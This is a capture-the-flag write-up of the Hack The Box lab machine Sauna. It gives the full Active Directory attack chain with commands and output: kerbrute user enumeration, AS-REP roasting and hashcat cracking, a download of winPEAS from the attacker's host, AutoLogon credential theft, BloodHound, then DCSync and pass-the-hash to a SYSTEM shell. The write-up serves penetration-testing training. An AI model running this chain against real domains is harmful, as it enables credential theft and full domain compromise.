@@ -1,0 +1,262 @@
+---
+title: "Sauna"
+description: "HackTheBox Sauna: employee names from the bank About page feed kerbrute and AS-REP roasting, WinPEAS finds AutoLogon credentials, and BloodHound reveals a DCSync right for pass-the-hash root."
+date: "2026-12-28"
+difficulty: "Easy"
+published: true
+---
+
+# Sauna
+
+[Machine link](https://app.hackthebox.com/machines/Sauna)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Sauna |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Windows (Server 2019) |
+| **Release** | 2020-02-15, retired 2020-07-18 |
+| **Target** | 10.129.95.180 |
+| **Domain** | EGOTISTICAL-BANK.LOCAL |
+| **Attack vector** | Kerbrute user enumeration, AS-REP roasting, WinRM, AutoLogon credentials, DCSync, pass-the-hash |
+
+## Summary
+
+Sauna is an easy Windows machine featuring Active Directory enumeration and exploitation. Candidate usernames are derived from the employee full names listed on the bank website, enabling an AS-REP roasting attack against an account (`fsmith`) that does not require Kerberos pre-authentication. Cracking the returned hash offline recovers `fsmith`'s password, granting WinRM access. Running winPEAS uncovers plaintext AutoLogon registry credentials for `svc_loanmanager`, and BloodHound reveals that this account holds the `DS-Replication-Get-Changes-All` extended right, allowing a DCSync attack to dump the Domain Administrator's NTLM hash and obtain a `NT AUTHORITY\SYSTEM` shell via Impacket's `psexec.py`.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+sudo nmap -sC -sV 10.129.95.180
+```
+
+```text
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-title: Egotistical Bank :: Home
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: EGOTISTICAL-BANK.LOCAL)
+445/tcp  open  microsoft-ds?
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (WinRM)
+Service Info: Host: SAUNA; OS: Windows
+```
+
+![The Egotistical Bank home page](/images/writeups/hackthebox/sauna-bank-home.png)
+
+### Task 1
+
+**What is the name of the HTML file that reveals the names of users working at the target company?**
+
+The About page lists the team:
+
+![The Meet The Team page listing employee names](/images/writeups/hackthebox/sauna-team.png)
+
+**Answer:** `about.html`
+
+### Task 2
+
+**Which user has Kerberos Pre-Authentication disabled?**
+
+Turn each full name into a candidate domain username and test them with kerbrute, which has to be run with sudo to copy and make the binary executable here:
+
+```bash
+cat user.txt
+```
+
+```text
+FergusSmith
+Fsmith
+ShaunCoins
+Scoins
+HugoBear
+Hbear
+BowieTaylor
+Btaylor
+SophieDriver
+Sdriver
+StevenKerb
+SKerb
+```
+
+```bash
+sudo /opt/kerbrute_linux_amd64 userenum --dc 10.129.95.180 -d EGOTISTICAL-BANK.LOCAL user.txt
+```
+
+```text
+[+] VALID USERNAME:       Fsmith@EGOTISTICAL-BANK.LOCAL
+Done! Tested 12 usernames (1 valid) in 0.304 seconds
+```
+
+**Answer:** `fsmith`
+
+### Task 3
+
+**What is the hash format returned from this AS-REP Roasting attack? Given the answer as the string between the first and third $ characters, including the $.**
+
+```bash
+echo "10.129.95.180 EGOTISTICAL-BANK.LOCAL" | sudo tee -a /etc/hosts
+GetNPUsers.py EGOTISTICAL-BANK.LOCAL/fsmith
+```
+
+```text
+[*] Cannot authenticate fsmith, getting its TGT
+$krb5asrep$23$fsmith@EGOTISTICAL-BANK.LOCAL:c58d936a...[truncated]
+```
+
+**Answer:** `$krb5asrep$23$`
+
+### Task 4
+
+**What is the password of the user fsmith?**
+
+The example hashes show mode `18200` for Kerberos 5 AS-REP:
+
+```console
+$ hashcat --example-hashes | less
+Hash mode #18200
+  Name................: Kerberos 5, etype 23, AS-REP
+```
+
+Crack the hash offline with rockyou:
+
+```bash
+hashcat -m 18200 -a 0 sauna.txt /usr/share/wordlists/rockyou.txt
+```
+
+```text
+$krb5asrep$23$fsmith@EGOTISTICAL-BANK.LOCAL:c58d936a...:Thes…es23
+```
+
+**Answer:** `Thes…es23`
+
+### Task 5
+
+**Now that you have a valid set of credentials, on what port can you connect to the machine and get an interactive shell?**
+
+WinRM listens on:
+
+**Answer:** `5985`
+
+### Task 6: User Flag
+
+Connect via Evil-WinRM:
+
+```bash
+evil-winrm -i EGOTISTICAL-BANK.LOCAL -u fsmith -p 'Thes…es23'
+```
+
+```console
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> type user.txt
+aca6…f418
+```
+
+---
+
+## Privilege Escalation
+
+### Task 7
+
+**What user is configured to autologin?**
+
+Serve winPEASx64.exe from an HTTP server, download it to the target and run it:
+
+```console
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> wget http://10.10.15.70:8000/winPEASx64.exe -outfile winpeas.exe
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> C:/Users/FSmith/Desktop/winpeas.exe
+```
+
+The AutoLogon section is the finding that matters:
+
+```text
+Looking for AutoLogon credentials (T1552.002)
+    Plaintext AutoLogon password found in Winlogon registry values
+    DefaultDomainName             :  EGOTISTICALBANK
+    DefaultUserName               :  EGOTISTICALBANK\svc_loanmanager
+    DefaultPassword               :  Mone…und!
+```
+
+**Answer:** `svc_loanmanager`
+
+### Task 8
+
+**What is the password of the svc_loanmanager user?**
+
+**Answer:** `Mone…und!`
+
+### Task 9
+
+**What is the dangerous permission does Bloodhound show the svc_loanmanager user has over the domain? If there is more than one permission, give the longest.**
+
+Upload SharpHound to the target, run it, download the resulting zip and load it into BloodHound locally:
+
+```console
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> upload /home/dreamer/SharpHound.exe
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> C:/Users/FSmith/Desktop/SharpHound.exe
+2026-12-28T17:27:08|INFORMATION|SharpHound Enumeration Completed! Happy Graphing!
+*Evil-WinRM* PS C:\Users\FSmith\Desktop> download C:/Users/FSmith/Desktop/20261228172707_BloodHound.zip
+```
+
+![BloodHound showing the SVC_LOANMGR user node](/images/writeups/hackthebox/sauna-bloodhound.png)
+
+The `bloodhound-start` tool serves the UI on `http://127.0.0.1:8080` with the default `admin` / `admin` credentials. Viewing `SVC_LOANMGR@EGOTISTICAL-BANK.LOCAL` shows its domain replication edge.
+
+**Answer:** `GetChangesAll`
+
+### Task 10
+
+**You know that the user svc_loanmanager is able to perform a DCSync attack. By doing so, you will get the hash for the Administrator user. What is the common name of the attack that allows users to authenticate with their hashes instead of cleartext passwords?**
+
+**Answer:** `Pass the Hash`
+
+### Root Flag
+
+DCSync the domain with the service account, then pass the hash with `psexec.py`:
+
+```bash
+impacket-secretsdump 'svc_loanmgr:Mone…und!@10.129.95.180'
+```
+
+```text
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:8234…f98e:::
+```
+
+```bash
+crackmapexec smb 10.129.95.180 -u Administrator --hash "aad3b435b51404eeaad3b435b51404ee:8234…f98e"
+impacket-psexec -hashes "aad3b435b51404eeaad3b435b51404ee:8234…f98e" -dc-ip 10.129.95.180 Administrator@10.129.95.180
+```
+
+```text
+[*] Found writable share ADMIN$
+[*] Uploading file TVaPGwvY.exe
+[*] Creating service cdKi on 10.129.95.180.....
+C:\Windows\system32> cd Users\Administrator\Desktop
+C:\Users\Administrator\Desktop> type root.txt
+f4bf…33f8
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Sauna](/images/writeups/hackthebox/sauna-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Employee pages are username wordlists.** The About page gave real names, and kerbrute confirmed which candidate had Kerberos pre-authentication disabled.
+- **AS-REP roasting needs no valid password.** Any unauthenticated user could request a TGT for `fsmith` and crack it offline with mode `18200`.
+- **WinPEAS still pays off on Windows.** A plaintext AutoLogon password in the Winlogon registry values handed over a service account without any cracking.
+- **BloodHound turns ACLs into a path.** `svc_loanmanager` holding `GetChangesAll` over the domain is a DCSync primitive, visible only once the graph was loaded.
+- **Pass-the-hash finishes the domain.** With the Administrator NT hash from secretsdump, `psexec.py` created a service and gave a `NT AUTHORITY\SYSTEM` shell.
